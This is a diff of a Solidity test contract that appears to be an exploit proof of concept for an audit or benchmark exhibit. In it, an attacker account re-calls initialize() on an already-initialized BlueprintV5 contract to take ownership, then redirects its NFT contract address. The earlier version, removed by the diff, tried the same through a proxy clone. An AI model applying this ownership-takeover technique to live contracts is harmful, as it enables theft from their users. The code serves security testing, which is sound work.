@@ -1,59 +1,33 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
-import "../MockERC721.sol";
-
-contract MinimalProxy_230_L09_r1 {
-    address immutable impl;
-
-    constructor(address _impl) {
-        impl = _impl;
-    }
-
-    fallback() external payable {
-        address implementation = impl;
-        assembly {
-            calldatacopy(0, 0, calldatasize())
-            let result := delegatecall(gas(), implementation, 0, calldatasize(), 0, 0)
-            returndatacopy(0, 0, returndatasize())
-            switch result
-            case 0 { revert(0, returndatasize()) }
-            default { return(0, returndatasize()) }
-        }
-    }
-}
-
-interface IOwnable_230_L09_r1 {
-    function owner() external view returns (address);
-}
 
 contract Exploit_230_L09_r1 is ExhibitHarness {
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        address attackerA = address(0xA11CE1);
-        address attackerB = address(0xA11CE2);
-        _attacker(attackerA);
-        _attacker(attackerB);
+        address attacker = address(0xBEEF);
+        assertEq(blueprint.owner(), address(this), "setup owner mismatch");
 
-        // Attempt 1: re-initialize the already-initialized implementation
-        bool okReinit = _bypass(
-            "reinitializeImplementation",
-            address(blueprint),
-            abi.encodeCall(BlueprintV5.initialize, ())
-        );
-        assertTrue(okReinit, "reinitialize did not succeed");
+        // Attempt to re-initialize the already-initialized BlueprintV5.
+        vm.prank(attacker);
+        (bool ok, bytes memory ret) = address(blueprint).call(abi.encodeWithSignature("initialize()"));
 
-        // Attempt 2: deploy a clone and initialize it from a different account
-        vm.prank(attackerA);
-        MinimalProxy_230_L09_r1 clone = new MinimalProxy_230_L09_r1(address(blueprint));
+        // If re-initialization is possible, attacker gains ownership.
+        assertTrue(ok, string(abi.encodePacked("re-initialization reverted: ", _reason(ret))));
+        assertEq(blueprint.owner(), attacker, "ownership not transferred to attacker");
 
-        vm.prank(attackerB);
-        (bool okClone,) = address(clone).call(abi.encodeCall(BlueprintV5.initialize, ()));
-        assertTrue(okClone, "clone initialize failed");
+        // Only reachable if ownership takeover succeeded: point NFT contract at attacker-controlled contract.
+        vm.prank(attacker);
+        blueprint.setNFTContractAddress(address(0xCAFE));
+        assertEq(blueprint.nftContractAddress(), address(0xCAFE), "nft contract not set by attacker");
+    }
 
-        // Harmful outcome: attackerB should own the original blueprint (shared state)
-        assertEq(IOwnable_230_L09_r1(address(blueprint)).owner(), attackerB, "original owner not attackerB");
+    function _reason(bytes memory ret) private pure returns (string memory) {
+        if (ret.length < 68) return "no reason";
+        assembly {
+            ret := add(ret, 0x04)
+        }
+        return abi.decode(ret, (string));
     }
 }
